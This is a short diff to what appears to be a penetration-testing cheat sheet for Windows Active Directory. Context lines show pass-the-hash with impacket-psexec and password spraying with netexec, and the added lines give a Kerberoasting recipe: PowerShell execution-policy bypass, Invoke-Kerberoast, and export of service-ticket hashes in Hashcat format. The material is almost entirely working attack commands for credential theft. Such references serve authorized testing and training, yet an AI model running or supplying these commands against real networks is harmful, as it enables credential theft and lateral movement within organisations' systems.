@@ -147,6 +147,12 @@ impacket-psexec -hashes 000000000000000000000000000000000:8d7a47a6f9f66b97b1bae4
 netexec <target(s)> -u username -p password --continue-on-success
 netexec <target(s)> -u username -p password --local-auth
 netexec <target(s)> -u ~/file_containing_usernames -p ~/file_containing_passwords 
+
+## must run in a domain user. otherwise it will output error msg.
+powershell -ep bypass
+PS C:\Users\Public> import-module ./Invoke-Kerberoast.ps1
+PS C:\Users\Public> Invoke-Kerberoast -erroraction silentlycontinue -OutputFormat Hashcat | Select-Object Hash | Out-File -filepath hash.txt -Width 8000
+
 ```
  
 ### dcsync
